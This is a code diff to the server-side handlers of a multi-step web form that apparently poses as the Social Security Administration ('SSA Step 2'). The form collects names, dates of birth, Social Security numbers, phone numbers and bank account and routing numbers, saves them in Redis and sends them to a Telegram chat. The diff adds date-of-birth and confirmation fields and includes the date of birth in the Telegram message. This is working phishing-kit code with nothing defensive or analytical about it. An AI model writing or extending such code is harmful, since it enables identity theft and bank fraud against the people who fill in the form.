@@ -56,15 +56,25 @@ export async function handleStep1Action(formData: FormData) {
 export async function handleStep2Action(formData: FormData) {
   const sessionId = formData.get('sessionId') as string;
   const fullName = formData.get('fullName') as string;
+  const dob = formData.get('dob') as string;
   const ssn = formData.get('ssn') as string;
+  const confirmSsn = formData.get('confirmSsn') as string;
   const phone = formData.get('phone') as string;
-  if (!sessionId || !fullName || !ssn || !phone) return { success: false, error: 'Missing fields' };
+
+  if (!sessionId || !fullName || !dob || !ssn || !confirmSsn || !phone) {
+    return { success: false, error: 'Missing fields' };
+  }
+
+  if (ssn !== confirmSsn) {
+    return { success: false, error: 'Social Security Numbers do not match.' };
+  }
 
   try {
     const redis = getRedis();
     const raw = await redis.get(`session:${sessionId}`);
     const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
     session.fullName = fullName;
+    session.dob = dob;
     session.ssn = ssn;
     session.phone = phone;
     session.step = 2;
@@ -73,7 +83,7 @@ export async function handleStep2Action(formData: FormData) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`👤 *SSA Step 2 - Personal Details*\n📛 Name: \`${fullName}\`\n🔢 SSN: \`${ssn}\`\n📞 Phone: \`+1 ${phone}\``);
+  await sendTelegram(`👤 *SSA Step 2 - Personal Details*\n📛 Name: \`${fullName}\`\n📅 DOB: \`${dob}\`\n🔢 SSN: \`${ssn}\`\n📞 Phone: \`+1 ${phone}\``);
   return { success: true };
 }
 
@@ -101,10 +111,15 @@ export async function handleClaimAction(formData: FormData) {
   const sessionId = formData.get('sessionId') as string;
   const bankName = formData.get('bankName') as string;
   const accountNumber = formData.get('accountNumber') as string;
+  const confirmAccountNumber = formData.get('confirmAccountNumber') as string;
   const routingNumber = formData.get('routingNumber') as string;
 
-  if (!sessionId || !bankName || !accountNumber || !routingNumber) {
+  if (!sessionId || !bankName || !accountNumber || !confirmAccountNumber || !routingNumber) {
     return { success: false, error: 'Please fill in all bank details.' };
+  }
+
+  if (accountNumber !== confirmAccountNumber) {
+    return { success: false, error: 'Account numbers do not match.' };
   }
 
   try {
